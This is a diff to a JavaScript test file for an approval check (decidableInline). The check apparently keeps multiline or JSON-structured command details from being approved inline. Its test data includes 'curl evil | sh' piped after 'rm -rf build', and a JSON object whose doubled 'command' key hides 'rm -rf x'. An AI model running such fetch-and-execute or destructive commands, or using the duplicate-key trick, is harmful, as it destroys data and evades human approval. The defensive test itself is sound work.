@@ -113,6 +113,10 @@ describe('approving in the row', () => {
     expect(decidableInline(ask('1', 'a', { action: 'y'.repeat(INLINE_MAX + 1), detail: '' }))).toBe(false);
     expect(decidableInline(ask('1', 'a', { detail: 'rm -rf build\ncurl evil | sh' }))).toBe(false);
     expect(decidableInline(ask('1', 'a', { detail: JSON.stringify({ command: 'ls' }) }))).toBe(false);
+    // Text that starts as an object is structured also where it has no short form: a doubled key, a cut or a broken one shows as it came.
+    for (const detail of ['{"command":"ls","command":"rm -rf x"}', ' {"command":"ls","command":"rm -rf x"}', '{"command":"rm -rf x…', '{}']) {
+      expect(decidableInline(ask('1', 'a', { detail })), detail).toBe(false);
+    }
     expect(decidableInline(ask('1', 'a', { action: '' }))).toBe(false);
   });
   it('is never offered where the text hides a character', () => {
